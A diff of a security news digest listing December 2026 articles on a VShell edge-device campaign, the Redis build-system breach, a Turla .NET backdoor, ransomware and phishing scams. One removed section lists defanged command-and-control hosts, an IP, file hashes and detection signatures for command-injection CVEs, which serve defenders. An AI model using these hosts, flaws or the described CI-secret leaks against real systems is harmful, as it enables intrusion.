 ### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
 2026-12-17 · Fortinet Blog · Secureworks
@@ -905,49 +1719,43 @@ Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
 
-### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
-2026-12-17 · Fortinet Threat Research · Secureworks
-Evidence: first-party · 2 sources · full text
+### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
+2026-12-17 · Infosecurity Magazine
+Evidence: press · single source · full text
 
-> FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
+> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
 
-Conclusion
+Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
 
-Unpatched edge hardware remains an easy foothold. A single script can install an implant designed for the correct CPU in memory-backed storage and schedule it to relaunch at every boot. Once active, it gives operators broad control over the host, while tampered pclntab metadata makes reverse engineering harder. Defenders should update or retire affected devices, keep administrative web panels off the internet, check /etc/rc.local for unexpected entries, and block the listed domains and IP addresses.
+Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
 
-Fortinet Protections
+The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
 
-The malware described in this report is detected and blocked by FortiGuard Antivirus as:
+From Test Results to Build Systems
 
-ELF/VShell.A!tr ELF64/VShell.A!tr BASH/Vshell.B!tr.dldr
+Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
 
-The FortiGuard AntiVirus service engine is integrated into FortiGate, FortiMail, FortiClient, and FortiEDR. Customers running these products with up-to-date signatures are protected against the malware components described in this report.
+Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
 
-The FortiGuard Web Filtering Service blocks the C2 server.
+The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
 
-FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities:
+According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
 
-CVE-2018-14558: 49352 Tenda.AC15.AC1900.Authenticated.Remote.Command.Injection.Vulnerability CVE-2020-10987: 58921 Multiple.Vendor.Devices.goform.Name.Parameter.Command.Injection.Vulnerability CVE-2023-30135: 58921 Multiple.Vendor.Devices.goform.Name.Parameter.Command.Injection.Vulnerability CVE-2025-9387: 58784 DCN.DCME-720.ip_block.Command.Injection
+Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
 
-Organizations seeking to strengthen foundational security awareness may also consider completing Fortinet Certified Fundamentals (FCF) training in Cybersecurity. This module is designed to help end users learn how to identify and protect themselves from phishing attacks.
+New Keys and a Review of Releases
 
-The FortiGuard IP Reputation and Anti-Botnet Security Service proactively blocks infrastructure associated with this campaign by correlating malicious IP intelligence collected from Fortinet’s global sensor network, CERT collaborations, MITRE, trusted industry partners, and other intelligence sources.
+Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
 
-If you believe this or any other cybersecurity threat has impacted your organization, contact our Global FortiGuard Incident Response Team for assistance.
+The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
 
-IOCs
+The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
 
-URLs
+It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
 
-wss://snowgirl[.]zki[.]lol/ws
+Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
 
-Hosts
-
-snowgirl[.]zki[.]lol ingest[.]zki[.]lol 5[.]161[.]217[.]124
-
-Files
-
-04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
+Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
 
 ### [KR: Wonju disability center hit by ransomware](https://databreaches.net/2026/12/17/kr-wonju-disability-center-hit-by-ransomware/)
 2026-12-17 · Databreaches.net
@@ -1401,7 +2209,7 @@ Note: This article has been expertly written and contributed by Ed Skoudis, Pres
 
 ### [A Zero-Click Spyware Attack Could Use Friend Requests to Hack Your WeChat](https://www.wired.com/story/a-malicious-friend-request-could-hack-wechat-accounts-with-zero-clicks/)
 2026-12-17 · Wired Security
-Evidence: press · 2 sources · full text
+Evidence: press · 3 sources · full text
 
 > This gives defenders an opportunity, the researchers say, to focus on using AI-aided vulnerability hunting to find and fix bugs that could be exploited for spyware before...
 
@@ -2645,28 +3453,6 @@ Graham Cluley
 
 Graham Cluley is an award-winning keynote speaker who has given presentations around the world about cybersecurity, hackers, and online privacy. A veteran of the computer security industry since the early 1990s, he wrote the first ever version of Dr Solomon's Anti-Virus Toolkit for Windows, makes regular media appearances, and hosts the popular "Smashing Security" podcast. Follow him on TikTok, LinkedIn, Bluesky and Mastodon, or drop him an email.
 
-### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
-2026-12-17 · The CyberWire
-Evidence: press · single source · full text
-
-> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
-
-This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
-
-Resources and links to stories:
-
-Our latest fraud and scams advisory
-
-Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
-
-FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
-
-7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
-
-Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
-
 ### [AI Phishing in 2027: Four Predictions for Security Leaders](https://cofense.com/blog/ai-phishing-in-2027-four-predictions-for-security-leaders)
 2026-12-17 · Cofense Blog
 Evidence: first-party · single source · full text
@@ -2795,9 +3581,31 @@ How can employees recognize AI-generated phishing emails? Employees should verif
 
 Can AI alone stop phishing attacks? AI automation can help security teams detect and respond to phishing at scale, but unfamiliar threats can still bypass automated defenses. Human oversight and employee-reported threats help identify and address these gaps.
 
+### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
+2026-12-17 · The CyberWire
+Evidence: press · single source · full text
+
+> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
+
+This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
+
+Resources and links to stories:
+
+Our latest fraud and scams advisory
+
+Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
+
+FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
+
+7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
+
+Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
+
 ### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.darkreading.com/cyberattacks-data-breaches/uae-saudi-institutions-hackers-hire)
 2026-12-17 · Dark Reading
-Evidence: press · single source · no text
+Evidence: press · 2 sources · no text
 
 ### [Redis recovering after attackers creamed creds, boosted backups](https://www.theregister.com/security/2026/12/17/redis-recovering-after-attackers-creamed-creds-boosted-backups/5317186)
 2026-12-17 · The Register Security
@@ -3989,21 +4797,27 @@ Evidence: press · single source · excerpt only
 
 Vilius Petkauskas reports about a leak discovered by the CyberNews team: A hacker left a server publicly accessible, exposing files taken from Frontier Airlines. Our research team discovered that the malicious actor stole over 742,000 flight booking records, some of which included full payment card details. The team discovered the server on September 15th, 2026....
 
-### [UK: Scottish health board warned twice before hackers stole two decades of patient data](https://databreaches.net/2026/12/16/uk-scottish-health-board-warned-twice-before-hackers-stole-two-decades-of-patient-data/)
-2026-12-16 · Databreaches.net
-Evidence: press · single source · excerpt only
+### [Alert: Scammers Continue to Target Holiday Shoppers](https://blog.knowbe4.com/alert-scammers-continue-to-target-holiday-shoppers)
+2026-12-16 · KnowBe4 Blog
+Evidence: first-party · single source · full text
 
-> Alexander Martin reports: A ransomware group that broke into a Scottish health board’s network in 2024 stole sensitive personal information on hundreds of thousands of people —...
+> With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue
 
-Alexander Martin reports: A ransomware group that broke into a Scottish health board’s network in 2024 stole sensitive personal information on hundreds of thousands of people — including children’s mental health records, genetic test results and sexual health information — Britain’s data protection regulator has found. The Information Commission — formerly the Information Commissioner’s Office...
+With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue.
 
-### [Almost 150,000 hit in latest data leak through VodafoneZiggo’s vendor](https://databreaches.net/2026/12/16/almost-150000-hit-in-latest-data-leak-through-vodafoneziggos-vendor/)
-2026-12-16 · Databreaches.net
-Evidence: press · single source · excerpt only
+“During Black Friday, we documented a network of at least 1,640 fraudulent brand outlets across 13 IP addresses at a Canadian hosting provider,” the researchers write. “Most used page titles in the pattern ‘Brand | Black Friday 70% Off.’ The network has since started adopting Christmas branding. One of the first examples impersonates artificial Christmas tree retailer Balsam Hill with ‘70% OFF Christmas Trees & Holiday Decor.’ A second Balsam Hill clone appeared on another address in the network on November 25, and a third was seen on Cloudflare in mid-November. A Villeroy & Boch ‘Christmas Decorations Outlet,’ registered on September 16, follows the same approach.”
 
-> Dutch News reports: Names and email addresses of some 148,000 VodafoneZiggo customers and staff have been leaked after hackers attacked a company the telecoms firm uses to issue...
+The scammers are persistent and quickly set up new sites to replace ones that are taken down. LevelBlue says this behavior will continue throughout the holiday season.
 
-Dutch News reports: Names and email addresses of some 148,000 VodafoneZiggo customers and staff have been leaked after hackers attacked a company the telecoms firm uses to issue vouchers. The attack hit Frontwave, an external partner that handles VodafoneZiggo’s voucher scheme, broadcaster NOS reported. In some cases, mobile phone numbers, customer numbers and voucher details...
+“The impersonated brands are premium and seasonal, which makes a 70% discount look plausible,” the researchers write. “None of the identified domains are associated with legitimate brands. Visitors risk receiving nothing or counterfeit goods, and card details entered at checkout can be reused for fraud. Multiple clones of the same retailer appearing within weeks show the economics: when a site is reported or taken down, the operator registers a replacement and redeploys the same storefront. Expect the same infrastructure to be adapted again for last-minute gifts and January sales.”
+
+The researchers note that social engineering attacks that target employees’ personal lives can lead to breaches that affect their employers.
+
+“This is not only a consumer problem: employees shop, book travel, and download games on corporate laptops and phones, so a lure that works on a work device or through a work identity becomes the organization's incident,” LevelBlue says.
+
+KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
+
+LevelBlue has the story: https://www.levelblue.com/blogs/spiderlabs-blog/same-scams-new-wrapping-as-holiday-fraud-returns-for-2026
 
 ### [Attacker Rigged Bex Log Redactor to Leak Cloud Secrets](https://www.infosecurity-magazine.com/news/bex-log-redactor-cloud-secrets-leak/)
 2026-12-16 · Infosecurity Magazine
@@ -4146,6 +4960,10 @@ Share the resources
 The young people who designed these resources say it better than any of us could. Please share the GSMA fact sheets, videos, and guides with one parent, school, or youth club this week. They're free for everyone to use.
 
 For more free resources to help your family stay safe online, visit KnowBe4's CAPY, our free Cyber Awareness Program for You.
+
+### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.proofpoint.com/us/newsroom/news/uae-saudi-institutions-targeted-hackers-hire)
+2026-12-16 · Proofpoint Blog · Proofpoint
+Evidence: first-party · 2 sources · no text
 
 ### [Bex attackers abuse GitHub Actions logs to steal cloud secrets](https://www.csoonline.com/article/4261730/bex-attackers-abuse-github-actions-logs-to-steal-cloud-secrets.html)
 2026-12-16 · CSO Online
@@ -11625,10 +12443,6 @@ Nick Tausek, lead security automation architect at Swimlane, believes Plume Cast
 
 “AI can help security operations teams compare weeks of gateway logs with activity on internal servers,” he recommended. A request from the gateway might look routine in isolation. The same gateway suddenly reaching servers it rarely talks to gives an analyst a specific lead to investigate.” Mandiant specifically identified Plume Castle as the actor behind the zero-day exploitation of a Microsoft SharePoint authentication bypass flaw (CVE-2026-56164) in May 2026. The fix for the flaw came later in July.
 
-### [Deloitte Notifies US Employees of Payroll Data Breach](https://news.google.com/rss/articles/CBMiiwFBVV95cUxOalB0SVFLZUZIbFpONmFCMklUdFVDbzVsc0JXbFk5ZW1tQnBLOEw1S1MzdWJiTUxkQy0xSjF1eWlPaHN5V2lfVkJwVk52N3BvOVc1bGh4OVlvd3VobjFfbHh6YXd4Y2lpZlRkN3RlZzJPcllQd0xUZXhxYUdQWGJUT0g0ZnNQMVRiY0k00gGQAUFVX3lxTE1fd2tSUW9CcTBYdUU4UlMyWnRoOXhmLWNKQ3JJUW03YW1idExUanBTdE40QTJOOXVQZXktYVFEdkh6TE9JdFh6ekt6MFpDN2tmNkw0T1pMeGJYUlM4ZUJVam12V2k5Nkp4TkNHNDYtYjQ4Q2tGR0k2U1hCaU0ySUdXc2poWjQ5ZXdnRlkxWGtnMA?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
 ### [Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness](https://cyble.com/blog/building-your-cryptographic-bill-of-materials/)
 2026-12-14 · Cyble
 Evidence: first-party · single source · full text
@@ -12537,6 +13351,10 @@ Volexity has assessed with medium confidence that StormBamboo is part of a large
 
 "StormBamboo aims to run a consistently high number of phishing campaigns at once while dedicating extra effort to specific, targeted operations against hardened targets," the company said. "The HEADACHE and Sliver activity discussed in this blog falls into the former category."
 
+### [Cyberattack at Deloitte, one of the world's largest consulting firms](https://news.google.com/rss/articles/CBMif0FVX3lxTE53dnpLaFlGNUZyMWg1T1BReUpoSmtuOG81ZnR2YWJ3MGthdnlXbkR1MEVGeE5oWTd2Vkx5ZVcwOUpxb1VRMktDZEZ1Y3lVTTNiUUJZR3ROLVdiWnI2SjNkLU0wVk5zNXhZVDA1OUREdWxxM3hHQ1RrV1ZjdktMMmc?oc=5)
+2026-12-13 · Google News: Deloitte · Deloitte
+Evidence: aggregator · aggregator only · no text
+
 ### [NemesIIS leads to multiple strains of ransomware](https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware)
 2026-12-13 · Sophos Blogs · Sophos
 Evidence: first-party · single source · full text
@@ -12964,50 +13782,6 @@ Evidence: aggregator · aggregator only · no text
 ### [Deloitte reports cybersecurity breach impacting US employee payroll information](https://news.google.com/rss/articles/CBMiqgFBVV95cUxPM0owTXJVTHZTYjB4ejdqSmxaRmNxa2pMUmxISjNOVkcxMkg5MFBxU2t6RWNaaTJaXzc5MGxsdGlDRGI3UWtXeGtSRXAzaUUwYnFLMERIWUtTTVNvMU1RUGkxMVFBOTR3UGk1azVsWUs0VnhqeVdhUkVMVjhGMnl0MHBjbk43WlJRR0pBSzdmRE9kZXMtWl92aUl3OHNvY2dQdk9DS1hUd2Q3Zw?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
-
-### [Microsoft Details ShadowWraith Windows Backdoor That Compiles and Runs C# in Memory](https://thehackernews.com/2026/12/microsoft-details-shadowwraith-windows.html)
-2026-12-12 · The Hacker News
-Evidence: press · 2 sources · full text
-
-> The team had seen only the built-in copy in use when it wrote the analysis, and it assesses that an operator could load the file later in an attack or during initial access
-
-Attackers suspected of belonging to Russia's Turla espionage group are using a Windows backdoor called ShadowWraith that compiles and runs C# source code sent by its operators in memory on an infected machine, Microsoft said yesterday.
-
-Because the code arrives from the operators, the backdoor's behavior is set after infection rather than being fixed in the file.
-
-The company's threat intelligence team tracks the operators as Storm-2453, a cluster it "assesses with moderate confidence is a sub-cluster of Secret Blizzard," its name for the group other researchers call Turla.
-
-The operators can send a block of code to run once, or have the backdoor compile it into a module that stays in memory for reuse. Other commands change a module's polling interval, add or remove command-server settings, stop execution, or remove the implant and its traces from the machine.
-
-Storm-2453 mainly targets networks in Asia and the Middle East, and both it and a second Secret Blizzard sub-cluster actively target networks in Ukraine, where much of the group's current activity is concentrated, according to the company.
-
-The analysis does not say when the backdoor was first observed, how it reaches a machine, or how many organizations were affected.
-
-The company's technical analysis focuses on a single sample: a 64-bit .NET executable. The team says the backdoor stands out from other .NET malware for the effort put into protecting its communication channel and for that choice between running code once and keeping it as a module.
-
-When it runs, the backdoor reads an XML configuration from a set file path or uses an encrypted copy built into the program. The team had seen only the built-in copy in use when it wrote the analysis, and it assesses that an operator could load the file later in an attack or during initial access.
-
-A configuration can hold several command servers. Each outgoing message is encrypted with a fresh 32-byte AES key, wrapped with an RSA public key from the configuration, and the hash of the encrypted message is signed so the server can verify it came from the implant. The result then passes through a second, configurable obfuscation layer, an XOR scheme in the samples analyzed, and goes to the server in a POST request.
-
-Secret Blizzard is the group whose Snake malware operations the U.S. Cybersecurity and Infrastructure Security Agency attributed to a unit within Russia's FSB's Center 16 on May 9, 2023, at the time of the Snake disruption.
-
-Microsoft says its main targets are foreign ministries, embassies, government offices, defense departments and defense companies, and that it collects documents, PDFs and email.
-
-The Storm label is the company's temporary name for a cluster of activity it has not yet tied with high confidence to a known actor. The second sub-cluster is what the company calls its Kazuar sub-cluster.
-
-Kazuar is the backdoor that the company detailed in its Kazuar analysis on May 14 as the basis for rebuilding into a modular botnet, and the sub-cluster mainly targets networks in Europe, Asia and South America.
-
-The same report covers two tools already in public view. FrostyStash, used by the Kazuar sub-cluster, is the framework Google Threat Intelligence Group calls STOCKSTAY, Microsoft says. Google made it public on June 25 in an earlier disclosure.
-
-FrostyStash splits its work across three programs: a network component that maintains a WebSocket connection to the command server, a system component that runs tasks such as file collection, screenshot capture, and command execution, and a bridge that passes work between them via a local SQLite database. Google's researchers traced suspected development of STOCKSTAY back to December 2022.
-
-FrostyMorph, the obfuscation library that protects both FrostyStash and Kazuar, is what the same researchers call K1MORPHER. It hides strings and other constants and builds the key to decode them from a GUID stored in the .NET assembly's metadata.
-
-The company published a deobfuscator for it yesterday in its deobfuscator repository on GitHub. The tool requires the .NET 10 SDK and a configuration file that specifies the sample's decryption functions, and its README says to run it only in a sandbox.
-
-The report names no vulnerability, so the response is detection and hunting rather than patching. Microsoft Defender Antivirus names the samples Backdoor:Win64/ShadowWraith.A!dha and Backdoor:MSIL/ShadowWraith.B!dha, and Defender for Endpoint raises an alert called Secret Blizzard actor activity detected.
-
-The rest of the report's hardening advice consists of Defender product settings and a firewall rule to block or restrict outbound RDP connections to public networks.
 
 ### [Deloitte US Payroll Data Hit By Cybersecurity Incident](https://news.google.com/rss/articles/CBMimAFBVV95cUxQcG85Ty10SnpZNHM1OEhEc0tNZXQ1QXNrV292c0Q4bmtvOUVPVmVYcGFxZkZtd0VfQjBGUE5wdnVwa0tGcWU4dUlzTUkyc0c5V0lSaE1GNWo0eGRDdkNLMHgwTzJoNVRUQ3NlV3RsTG81MUUxZGxac2FaWVhSYUg5ZDlBeW9UMWtsaksxSmFYY3duOTRocXZmVw?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
@@ -13454,26 +14228,6 @@ Monthly threat intelligence updates on emerging attacks and vulnerabilities help
 And because we sit on 30-plus insurance panels around the globe, you don’t have to choose between access and a commitment.
 
 Response capacity across the industry won’t catch up overnight. If your organization is ready to know who answers the call, reach out to us or contact your broker to learn more about the Aurora Incident360 Retainer.
-
-### [Alert: Phishing Pages Target Spanish Speakers With Android Malware](https://blog.knowbe4.com/alert-phishing-pages-target-spanish-speakers-with-android-malware)
-2026-12-11 · KnowBe4 Blog
-Evidence: first-party · single source · full text
-
-> ” Commodity malware offerings allow unskilled criminals to launch sophisticated social engineering campaigns with very little effort
-
-Researchers at DomainTools warn that malicious websites are posing as Google Chrome update pages to trick users into installing malware. The phishing pages are in Spanish and appear to be targeting users in Latin America.
-
-“DomainTools Investigations identified a website that poses as a Spanish-language Google Chrome update page and tricks visitors into installing a malicious Android app,” the researchers write. “The app installs BTMOB, a remote access trojan that its developer sells to criminals as a service. Once the victim grants accessibility permissions, BTMOB can watch the screen, read and send text messages, redirect phone calls, record what the user types, show fake login screens to steal credentials, and mine cryptocurrency on the phone. The app uses several layers of encryption and a deliberately malformed file structure to slow down security analysis.”
-
-Commodity malware offerings allow unskilled criminals to launch sophisticated social engineering campaigns with very little effort.
-
-“BTMOB is sold with a builder, so the operator of this campaign needed little more than a lure page and a low-cost domain to deliver a RAT that can read messages, control the screen, and steal credentials,” DomainTools says. “The Spanish-language lure and related domains, along with ESET's reporting on BTMOB campaigns in Argentina, suggest the campaign targets Spanish-speaking users.”
-
-Users should avoid installing Android apps from outside an official store to protect themselves from malware. While malicious apps sometimes make their way into the official Google Play Store, it’s still much safer than downloading apps from untrusted sites on the internet.
-
-AI-native security awareness training can give your organization an essential layer of defense by teaching your employees how to thwart social engineering attacks. KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
-
-DomainTools has the story: https://dti.domaintools.com/securitysnacks/securitysnack-btmob-android-rat-targeting-spanish-speakers
 
 ### [ShadowWraith & FrostyMorph: Reverse engineering Secret Blizzard’s .NET arsenal](https://www.microsoft.com/en-us/security/blog/2026/12/11/shadowwraith-frostymorph-reverse-engineering-secret-blizzards-net-arsenal/)
 2026-12-11 · Microsoft Security Blog · Microsoft Security
@@ -14172,6 +14926,28 @@ Use a unique password for each account and enable multifactor authentication whe
 If you were involved in a data breach, we have a guide that outlines the general steps you should follow, called Involved in a data breach? Here’s what you need to know.
 
 Someone’s got their eye on your personal information. Make sure it’s us.
+
+### [ISMG Security Report: AI-Assisted Phishing Gets Real](https://www.proofpoint.com/us/newsroom/news/ismg-security-report-ai-assisted-phishing-gets-real)
+2026-12-11 · Proofpoint Blog · Proofpoint
+Evidence: first-party · single source · full text
+
+> And when deception becomes nearly indistinguishable from legitimate business communications, trust itself becomes part of the attack surface
+
+Anti-Phishing, DMARC , Business Email Compromise (BEC) , Cybercrime
+
+ISMG Security Report: AI-Assisted Phishing Gets Real
+
+AI Is Making Cyber Deception More Convincing - and Harder to Detect Tiffany Wang • December 11, 2026
+
+Credit Eligible
+
